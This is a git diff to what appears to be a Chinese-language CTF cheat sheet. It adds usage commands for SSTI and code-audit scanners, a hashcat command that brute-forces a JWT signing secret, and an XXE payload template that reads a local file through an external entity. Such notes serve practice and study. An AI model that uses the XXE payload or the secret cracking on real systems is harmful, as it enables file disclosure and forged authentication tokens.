@@ -1,6 +1,20 @@
+# CVE
+
+
+
+## 1. file_get_contents()利用
+
+### 1.1 CVE-2024-2961
+
+
+
 # 脚本库
 
+
+
 ## 爬虫
+
+
 
 ### 1. 同步
 
@@ -240,3 +254,174 @@ async def async_post(
     return None
 ```
 
+
+
+# 工具库
+
+
+
+## SSTI
+
+
+
+### fenjing
+
+
+
+#### 1. 安装
+
+```shell
+pip install fenjing
+```
+
+
+
+#### 2. 使用
+
+##### 2.1 页面
+
+```shell
+fenjing webui
+```
+
+
+
+##### 2.2 命令行
+
+```shell
+fenjing scan --url <url>
+```
+
+
+
+## 代码审计
+
+
+
+### mikmbr（Python）
+
+
+
+#### 1. 安装
+
+```shell
+pip install mikmbr
+```
+
+
+
+#### 2. 使用
+
+```shell
+mikmbr scan app.py
+```
+
+
+
+### bandit（Python）
+
+
+
+#### 1. 安装
+
+```shell
+pip install bandit
+```
+
+
+
+#### 2. 使用
+
+```shell
+bandit -r 代码文件/目录
+```
+
+
+
+### semgrep（PHP）
+
+
+
+#### 1. 安装
+
+```shell
+pip install semgrep
+```
+
+```shell
+semgrep --config p/php --metrics=off ./
+```
+
+```shell
+semgrep --config ./my-rules.yml --metrics=off ./src
+```
+
+
+
+#### 2. 使用
+
+##### 2.1 目录
+
+```shell
+semgrep scan --config p/php --metrics=off ./src
+```
+
+##### 2.2 文件
+
+```shell
+semgrep scan --config p/php --metrics=off index.php
+```
+
+##### 2.3 多规则集
+
+```shell
+semgrep scan --config p/php --config p/security-audit --config p/owasp-top-ten --metrics=off ./src
+```
+
+##### 2.4 仅 .php
+
+```shell
+semgrep scan --config p/php --metrics=off --include="*.php" ./src
+```
+
+
+
+# JWT
+
+
+
+## 爆破Secret-Key
+
+
+
+### 1. HashCat
+
+#### 1.1 爆破
+
+```shell
+hashcat -m 16500 -a 0 jwt.txt rockyou.txt
+```
+
+
+
+#### 1.2 查看
+
+```shell
+hashcat -m 16500 jwt.txt --show
+```
+
+
+
+# XXE
+
+
+
+## 1. 模板
+
+```xml
+<?xml version="1.0" encoding="utf-8"?>
+<!DOCTYPE note [
+<!ENTITY xxe SYSTEM "file:///flag">
+]>
+<user><username>&xxe;</username><password>123456</password></user>
+```
